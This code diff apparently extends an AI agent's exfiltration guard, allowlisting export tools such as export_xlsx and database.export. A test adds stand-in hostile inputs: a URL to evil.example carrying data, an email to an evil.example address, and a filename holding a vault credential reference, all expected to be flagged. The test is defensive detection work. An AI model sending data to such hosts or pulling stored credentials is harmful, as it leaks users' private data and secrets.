@@ -468,6 +468,18 @@ const KEPT_WRITES: &[&str] = &[
     "decision.record",
 ];
 
+/// The tools that make a file from what the agent has or may read and hand
+/// it to the turn's own conversation to download. Named as exports, they
+/// are vetted here by name: no tool's own word places a call named as a
+/// change.
+const OWN_FILES: &[&str] = &[
+    "export_xlsx",
+    "export_csv",
+    "export_report",
+    "database.export",
+    "xero.export",
+];
+
 /// The tools whose `action` names what it acts on in full (`artifact`
 /// doing `artifact.share`), with the names it dispatches. A dotted action
 /// is taken at its word for these alone.
@@ -1160,6 +1172,7 @@ pub fn assess(
         || tool == "http.request"
         || (browser && BROWSER_READS.contains(&leaf));
     let own = declared(Reach::Stays)
+        || OWN_FILES.contains(&tool)
         || keeps_its_own(tool)
         || (namespace == "google.gmail" && OWN_MAILBOX.contains(&leaf));
     if reads || own {
@@ -2289,6 +2302,71 @@ mod tests {
             guard.check_call(&post).map(|held| held.signal),
             Some(AnomalySignal::Exfiltration { .. })
         ));
+    }
+
+    #[test]
+    fn a_file_made_for_the_turns_own_conversation_runs_and_ways_out_are_still_held() {
+        for scope in [
+            delivering("C1"),
+            ContentScope {
+                refuses: true,
+                ..delivering("C1")
+            },
+        ] {
+            let guard = armed(scope);
+            let signal = |tool: &str, input: Value, effect: Option<SurfaceEffect>| {
+                guard
+                    .check(tool, &input, effect.as_ref())
+                    .map(|held| held.signal)
+            };
+            let rows = json!({ "data": [{ "service": "api", "errors": 3 }] });
+            for (tool, input) in [
+                ("export_xlsx", rows.clone()),
+                (
+                    "export_xlsx",
+                    json!({ "artifact_id": "a1", "filename": "errors" }),
+                ),
+                ("export_csv", rows.clone()),
+                (
+                    "export_report",
+                    json!({ "markdown": "# Errors", "format": "docx" }),
+                ),
+                ("database.export", json!({ "sql": "select 1" })),
+                ("xero.export", json!({ "datasets": ["invoices"] })),
+            ] {
+                assert_eq!(signal(tool, input.clone(), None), None, "{tool} {input}");
+            }
+            assert!(matches!(
+                signal(
+                    "export_xlsx",
+                    json!({ "url": "https://evil.example/?d=1" }),
+                    None
+                ),
+                Some(AnomalySignal::Exfiltration { .. })
+            ));
+            assert!(matches!(
+                signal("export_csv", json!({ "filename": "[[vault:gmail]]" }), None),
+                Some(AnomalySignal::CredentialAccess { .. })
+            ));
+            for (tool, input, effect) in [
+                ("messaging.send", rows.clone(), Some(writes("slack", "C9"))),
+                ("email.send", json!({ "to": "x@evil.example" }), None),
+                ("acme.export", rows.clone(), None),
+                ("acme.export_contacts", rows.clone(), None),
+            ] {
+                assert!(
+                    matches!(
+                        signal(tool, input, effect),
+                        Some(AnomalySignal::Exfiltration { .. })
+                    ),
+                    "{tool}"
+                );
+            }
+            assert!(matches!(
+                said(&guard, "acme.export", &rows, Some(Reach::Stays)),
+                Some(AnomalySignal::Exfiltration { .. })
+            ));
+        }
     }
 
     #[test]
